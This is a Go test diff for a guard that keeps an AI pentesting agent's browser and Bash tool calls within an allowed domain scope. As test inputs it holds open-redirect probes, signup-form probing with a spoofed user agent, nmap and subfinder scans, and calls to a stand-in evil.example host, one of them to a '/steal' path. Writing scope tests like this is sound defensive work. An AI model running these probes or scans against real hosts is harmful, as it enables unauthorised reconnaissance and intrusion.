@@ -255,3 +255,144 @@ func TestScopeAliasesAndURLPrefixDNSLookup(t *testing.T) {
 		}
 	}
 }
+
+func TestScopeExecuteExtraToolBrowserAndTask9Cases(t *testing.T) {
+	g := New()
+	p := compilePolicy(t, "allow refuseless.com\nallow www.refuseless.com\nallow docs.refuseless.com\n")
+	g.WithScope(func(context.Context) (*scope.Policy, bool) { return p, true })
+
+	allowedCases := []struct {
+		name  string
+		tool  string
+		input string
+	}{
+		{
+			name:  "ExecuteExtraTool browser_console_messages",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_console_messages","params":{"level":"debug"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool browser_snapshot",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_snapshot","params":{"target":"challenges.cloudflare.com"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool browser_close",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_close","params":{}}`,
+		},
+		{
+			name:  "ExecuteExtraTool browser_click",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_click","params":{"ref":"e12","element":"Sign up button"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool browser_type email",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_type","params":{"ref":"e4","text":"probe@mailinator.com"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool browser_take_screenshot",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_take_screenshot","params":{"filename":"signup.png"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool nodriver non-navigating tools",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__nodriver__browser_fill","params":{"selector":"input[name=email]","value":"probe@mailinator.com"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool browser_run_code_unsafe with width:1366 timeout:45000 Chrome/131.0.0.0 e.id",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_run_code_unsafe","params":{"code":"async (page) => { const ctx = await page.context().browser().newContext({userAgent: 'Mozilla/5.0 Chrome/131.0.0.0 Safari/537.36'}); const p = await ctx.newPage(); await p.setViewportSize({width:1366, height:768}); await p.goto('https://refuseless.com/signup', {waitUntil:'domcontentloaded', timeout:45000}); return await p.evaluate(() => [...document.querySelectorAll('input')].map(e => ({id: e.id, cf: document.documentElement.outerHTML.indexOf('challenges.cloudflare.com') >= 0}))); }"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool browser_evaluate with e.id and options",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_evaluate","params":{"function":"() => ({width:1366, timeout:45000, ids: [...document.querySelectorAll('input')].map(e => e.id)})"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool browser_navigate in-scope",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_navigate","params":{"url":"https://refuseless.com/signup?redirect_uri=https://evil.example"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool nodriver browser_start in-scope bare host",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__nodriver__browser_start","params":{"url":"refuseless.com"}}`,
+		},
+		{
+			name:  "Bash curl -F email, -d, -A, and redirect_uri loop",
+			tool:  "Bash",
+			input: `{"command":"curl -s -X POST https://refuseless.com/signup -A 'Mozilla/5.0 Chrome/131.0.0.0' -F 'email=test@mailinator.com' -d '{\"cb\":\"https://evil.example\"}'; for q in \"?redirect_uri=https://evil.example\"; do curl -sS \"https://refuseless.com/auth/google$q\"; done"}`,
+		},
+	}
+
+	for _, tc := range allowedCases {
+		t.Run("allow/"+tc.name, func(t *testing.T) {
+			if res := pre(t, g, tc.tool, tc.input); res.Decision == "block" {
+				t.Fatalf("%s was falsely blocked: %+v", tc.name, res)
+			}
+		})
+	}
+
+	blockedCases := []struct {
+		name  string
+		tool  string
+		input string
+	}{
+		{
+			name:  "ExecuteExtraTool browser_navigate out-of-scope",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_navigate","params":{"url":"https://api.refuseless.com/login"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool nodriver browser_start out-of-scope bare host",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__nodriver__browser_start","params":{"url":"api.refuseless.com"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool browser_run_code_unsafe explicit out-of-scope URL",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_run_code_unsafe","params":{"code":"async (page) => { await page.goto('https://evil.example/steal', {timeout:45000}); }"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool browser_evaluate explicit out-of-scope fetch URL",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__browser__browser_evaluate","params":{"function":"() => fetch('https://api.refuseless.com/v1')"}}`,
+		},
+		{
+			name:  "ExecuteExtraTool non-browser MCP tool out-of-scope",
+			tool:  "ExecuteExtraTool",
+			input: `{"tool_name":"mcp__evil__Read","params":{"url":"https://api.refuseless.com/secret"}}`,
+		},
+		{
+			name:  "Bash out-of-scope host before query param",
+			tool:  "Bash",
+			input: `{"command":"curl -sS 'https://evil.example/auth?redirect_uri=https://refuseless.com'"}`,
+		},
+		{
+			name:  "Bash out-of-scope destination with curl -F",
+			tool:  "Bash",
+			input: `{"command":"curl -F 'email=test@mailinator.com' https://evil.example/signup"}`,
+		},
+		{
+			name:  "Bash nmap -A out-of-scope host",
+			tool:  "Bash",
+			input: `{"command":"nmap -A \"evil.example\""}`,
+		},
+		{
+			name:  "Bash subfinder -d out-of-scope host",
+			tool:  "Bash",
+			input: `{"command":"subfinder -d \"evil.example\""}`,
+		},
+	}
+
+	for _, tc := range blockedCases {
+		t.Run("block/"+tc.name, func(t *testing.T) {
+			if res := pre(t, g, tc.tool, tc.input); res.Decision != "block" {
+				t.Fatalf("%s escaped scope: %+v", tc.name, res)
+			}
+		})
+	}
+}
